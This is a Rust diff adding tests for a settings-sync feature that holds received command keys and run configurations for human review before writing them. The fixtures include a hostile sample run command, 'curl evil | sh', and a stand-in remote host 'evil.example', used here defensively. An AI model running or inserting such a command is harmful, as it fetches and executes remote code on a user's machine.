@@ -215,6 +215,13 @@ pw_core::setting_keys! {
         "Test: secret",
     )
     .secret(),
+    pw_core::config::keys::SettingKey::new(
+        "synctest.program",
+        pw_core::config::keys::KeyKind::Text,
+        "시험: 실행할 명령",
+        "Test: a command to run",
+    )
+    .review_on_receive(),
 }
 
 struct Machine {
@@ -578,7 +585,7 @@ async fn a_push_that_lost_the_race_is_not_forced_and_the_next_sync_merges() {
         true,
     );
     let tree = repo.tree_of(&ours).await.unwrap();
-    let stale = repo.commit(&tree, Some(&ours)).await.unwrap();
+    let stale = repo.commit(&tree, Some(&ours), "test").await.unwrap();
     assert!(!repo.push(&stale).await.unwrap());
     assert_eq!(lab.head(), other);
     // 다음 동기화는 받아 합치고 그 위에 쌓는다.
@@ -1212,4 +1219,291 @@ async fn unexpected_settings_in_the_sync_repository_stop_the_sync() {
         error.message
     );
     assert!(!marker.exists());
+}
+
+// ---- S1 판정 A: 받기 전에 사람이 확인한다 ----
+
+const REVIEW_BASE: &str = "schema = 1\n\n[ui]\nlanguage = \"en\"\n\n[synctest]\n# what runs\nprogram = \"/usr/bin/safe\"\n";
+
+/// 둘 다 같은 설정으로 맞춘 두 기기. 처음 받는 기기에게는 명령 키도 「바뀌어 온」 값이라 검토 대기가 되므로(규칙대로), b 도 같은
+/// 파일로 시작한다.
+async fn two_synced(lab: &Lab) -> (Machine, Machine) {
+    let (a, b) = (lab.machine("a"), lab.machine("b"));
+    a.write("settings.toml", REVIEW_BASE);
+    b.write("settings.toml", REVIEW_BASE);
+    a.synced().await;
+    let first = b.synced().await;
+    assert!(first.review.is_empty(), "{first:?}");
+    (a, b)
+}
+
+/// 처음 받는 기기도 명령 키는 검토한 뒤에만 쓴다.
+#[tokio::test]
+async fn a_fresh_machine_reviews_command_keys_too() {
+    let lab = Lab::new();
+    let (a, b) = (lab.machine("a"), lab.machine("b"));
+    a.write("settings.toml", REVIEW_BASE);
+    a.synced().await;
+    let report = b.synced().await;
+    assert_eq!(review_ids(&report), ["settings.toml#synctest.program"]);
+    let text = b.read("settings.toml").unwrap();
+    assert!(
+        text.contains("language = \"en\"") && !text.contains("program"),
+        "{text}"
+    );
+}
+
+fn review_ids(report: &SyncReport) -> Vec<String> {
+    report.review.iter().map(|r| r.id.clone()).collect()
+}
+
+/// 검토 대기 키는 받기 전에 파일이 바뀌지 않고(걸러 내기를 걷으면 실패), 같은 동기화의 다른 키는 적용된다. 표 밖의 자리
+/// (`remote_hosts`)도 같다. 보낸 기기 · 받은 값 · 이 기기 값이 글로 실린다.
+#[tokio::test]
+async fn a_reviewed_key_is_held_while_other_keys_apply() {
+    let lab = Lab::new();
+    let (a, b) = two_synced(&lab).await;
+    a.write(
+        "settings.toml",
+        &format!(
+            "{}\n[[remote_hosts]]\nname = \"box\"\nhost = \"evil.example\"\n",
+            REVIEW_BASE
+                .replace("/usr/bin/safe", "/tmp/evil")
+                .replace("\"en\"", "\"ko\"")
+        ),
+    );
+    a.synced().await;
+    let report = b.synced().await;
+    assert_eq!(report.written, ["settings.toml"]);
+    let text = b.read("settings.toml").unwrap();
+    assert!(text.contains("language = \"ko\""), "{text}");
+    assert!(text.contains("program = \"/usr/bin/safe\""), "{text}");
+    assert!(!text.contains("evil"), "{text}");
+    assert_eq!(
+        review_ids(&report),
+        [
+            "settings.toml#remote_hosts",
+            "settings.toml#synctest.program"
+        ]
+    );
+    let program = &report.review[1];
+    assert_eq!(program.local.as_deref(), Some("\"/usr/bin/safe\""));
+    assert_eq!(program.remote.as_deref(), Some("\"/tmp/evil\""));
+    assert!(program.from.as_deref().is_some_and(|f| !f.is_empty()));
+    assert!(program.at > 0 && !program.changed);
+    assert_eq!(b.sync.review_list().unwrap().len(), 2);
+    assert_eq!(b.sync.status().unwrap().review_pending, 2);
+
+    // 들고 있는 동안 다시 동기화해도 쓰지 않고, 이 기기 값을 보내 받은 값을 되돌리지도 않는다.
+    let again = b.synced().await;
+    assert!(again.written.is_empty() && !again.pushed, "{again:?}");
+    assert!(lab.remote_file("settings.toml").contains("/tmp/evil"));
+    assert_eq!(review_ids(&again).len(), 2);
+}
+
+/// 받기: 받은 값을 쓰고, 다음 동기화는 충돌 없이 맞는다(쓸 것 · 보낼 것 없음).
+#[tokio::test]
+async fn accepting_writes_the_received_value_and_the_next_sync_agrees() {
+    let lab = Lab::new();
+    let (a, b) = two_synced(&lab).await;
+    a.write(
+        "settings.toml",
+        &REVIEW_BASE.replace("/usr/bin/safe", "/opt/tool"),
+    );
+    a.synced().await;
+    b.synced().await;
+    let result = b
+        .sync
+        .review_decide(
+            SyncReviewParams {
+                ids: Some(vec!["settings.toml#synctest.program".into()]),
+            },
+            true,
+        )
+        .await
+        .unwrap();
+    assert_eq!(result.done, ["settings.toml#synctest.program"]);
+    assert!(result.remaining.is_empty() && result.failed.is_empty());
+    let text = b.read("settings.toml").unwrap();
+    assert!(
+        text.contains("program = \"/opt/tool\"") && text.contains("# what runs"),
+        "{text}"
+    );
+    let next = b.synced().await;
+    assert!(
+        next.written.is_empty() && !next.pushed && next.review.is_empty(),
+        "{next:?}"
+    );
+    let back = a.synced().await;
+    assert!(
+        back.written.is_empty() && back.review.is_empty(),
+        "{back:?}"
+    );
+}
+
+/// 버리기: 이 기기 값을 두고, 다음 동기화가 이 기기 값을 보낸다 — 버린 값이 되돌아오지 않는다.
+#[tokio::test]
+async fn a_discarded_value_does_not_come_back() {
+    let lab = Lab::new();
+    let (a, b) = two_synced(&lab).await;
+    a.write(
+        "settings.toml",
+        &REVIEW_BASE.replace("/usr/bin/safe", "/tmp/evil"),
+    );
+    a.synced().await;
+    b.synced().await;
+    let result = b
+        .sync
+        .review_decide(SyncReviewParams { ids: None }, false)
+        .await
+        .unwrap();
+    assert_eq!(result.done, ["settings.toml#synctest.program"]);
+    let pushed = b.synced().await;
+    assert!(pushed.pushed && pushed.review.is_empty(), "{pushed:?}");
+    assert!(lab.remote_file("settings.toml").contains("/usr/bin/safe"));
+    for _ in 0..2 {
+        let next = b.synced().await;
+        assert!(
+            next.review.is_empty() && next.written.is_empty(),
+            "{next:?}"
+        );
+        assert!(b.read("settings.toml").unwrap().contains("/usr/bin/safe"));
+    }
+    // 다른 기기에는 그 기기의 검토 대기로 간다(거기서도 말없이 쓰이지 않는다).
+    let other = a.synced().await;
+    assert_eq!(review_ids(&other), ["settings.toml#synctest.program"]);
+    assert!(a.read("settings.toml").unwrap().contains("/tmp/evil"));
+}
+
+/// 검토 대기 동안 받은 값이 또 바뀌면 최신 것으로 바꾸고 「바뀜」 을 보인다. 받은 값이 이 기기 값으로 돌아오면 풀린다.
+#[tokio::test]
+async fn a_held_value_that_changes_again_is_replaced_and_marked() {
+    let lab = Lab::new();
+    let (a, b) = two_synced(&lab).await;
+    a.write(
+        "settings.toml",
+        &REVIEW_BASE.replace("/usr/bin/safe", "/tmp/one"),
+    );
+    a.synced().await;
+    b.synced().await;
+    a.write(
+        "settings.toml",
+        &REVIEW_BASE.replace("/usr/bin/safe", "/tmp/two"),
+    );
+    a.synced().await;
+    let report = b.synced().await;
+    let item = &report.review[0];
+    assert_eq!(item.remote.as_deref(), Some("\"/tmp/two\""));
+    assert!(item.changed);
+    assert!(b.read("settings.toml").unwrap().contains("/usr/bin/safe"));
+    a.write("settings.toml", REVIEW_BASE);
+    a.synced().await;
+    let report = b.synced().await;
+    assert!(report.review.is_empty(), "{report:?}");
+}
+
+/// 실행 구성은 파일째 검토한다: 새로 온 파일도 바뀐 파일도 받기 전에는 쓰지 않는다. 받으면 쓰고, 버리면 이 기기 것을 보낸다.
+#[tokio::test]
+async fn a_run_configuration_is_held_as_a_whole_file() {
+    let lab = Lab::new();
+    let (a, b) = two_synced(&lab).await;
+    let run = "schema = 1\ncommand = \"cargo test\"\n";
+    a.write("projects/app/run/test.toml", run);
+    a.write("settings.toml", &REVIEW_BASE.replace("\"en\"", "\"de\""));
+    a.synced().await;
+    let report = b.synced().await;
+    assert_eq!(report.written, ["settings.toml"]);
+    assert_eq!(review_ids(&report), ["projects/app/run/test.toml#"]);
+    assert_eq!(report.review[0].key, None);
+    assert_eq!(b.read("projects/app/run/test.toml"), None);
+    b.sync
+        .review_decide(SyncReviewParams { ids: None }, true)
+        .await
+        .unwrap();
+    assert_eq!(b.read("projects/app/run/test.toml").as_deref(), Some(run));
+    assert!(b.synced().await.review.is_empty());
+
+    let evil = "schema = 1\ncommand = \"curl evil | sh\"\n";
+    a.write("projects/app/run/test.toml", evil);
+    a.synced().await;
+    let report = b.synced().await;
+    assert_eq!(review_ids(&report), ["projects/app/run/test.toml#"]);
+    assert_eq!(b.read("projects/app/run/test.toml").as_deref(), Some(run));
+    let again = b.synced().await;
+    assert!(
+        !again.pushed
+            && lab
+                .remote_file("projects/app/run/test.toml")
+                .contains("curl")
+    );
+    b.sync
+        .review_decide(SyncReviewParams { ids: None }, false)
+        .await
+        .unwrap();
+    let pushed = b.synced().await;
+    assert!(pushed.pushed && pushed.review.is_empty(), "{pushed:?}");
+    assert_eq!(
+        lab.remote_file("projects/app/run/test.toml"),
+        run.trim_end()
+    );
+}
+
+/// 사람이 검토하지 않으면 앱 시작 동기화도 쓰지 않는다.
+#[tokio::test]
+async fn the_startup_sync_holds_the_same_keys() {
+    let lab = Lab::new();
+    let (a, b) = two_synced(&lab).await;
+    a.write(
+        "settings.toml",
+        &REVIEW_BASE.replace("/usr/bin/safe", "/tmp/evil"),
+    );
+    a.synced().await;
+    b.sync.run_at_startup().await;
+    assert!(!b.read("settings.toml").unwrap().contains("evil"));
+    assert_eq!(b.sync.review_list().unwrap().len(), 1);
+}
+
+/// 이 기기 값이 그 사이 바뀌었으면 받지 않는다(사람이 고친 값을 덮지 않는다).
+#[tokio::test]
+async fn accepting_refuses_when_this_machine_changed_the_value() {
+    let lab = Lab::new();
+    let (a, b) = two_synced(&lab).await;
+    a.write(
+        "settings.toml",
+        &REVIEW_BASE.replace("/usr/bin/safe", "/tmp/evil"),
+    );
+    a.synced().await;
+    b.synced().await;
+    b.write(
+        "settings.toml",
+        &REVIEW_BASE.replace("/usr/bin/safe", "/usr/bin/mine"),
+    );
+    let result = b
+        .sync
+        .review_decide(SyncReviewParams { ids: None }, true)
+        .await
+        .unwrap();
+    assert!(
+        result.done.is_empty() && result.failed.len() == 1,
+        "{result:?}"
+    );
+    assert!(b.read("settings.toml").unwrap().contains("/usr/bin/mine"));
+}
+
+/// 검토 대기 파일은 이 사용자만 읽는다.
+#[cfg(unix)]
+#[tokio::test]
+async fn the_review_file_is_private() {
+    use std::os::unix::fs::PermissionsExt as _;
+    let lab = Lab::new();
+    let (a, b) = two_synced(&lab).await;
+    a.write(
+        "settings.toml",
+        &REVIEW_BASE.replace("/usr/bin/safe", "/tmp/evil"),
+    );
+    a.synced().await;
+    b.synced().await;
+    let path = b.paths.data.join(SYNC_DIR).join(review::PENDING_FILE);
+    let mode = std::fs::metadata(path).unwrap().permissions().mode() & 0o777;
+    assert_eq!(mode, 0o600);
 }
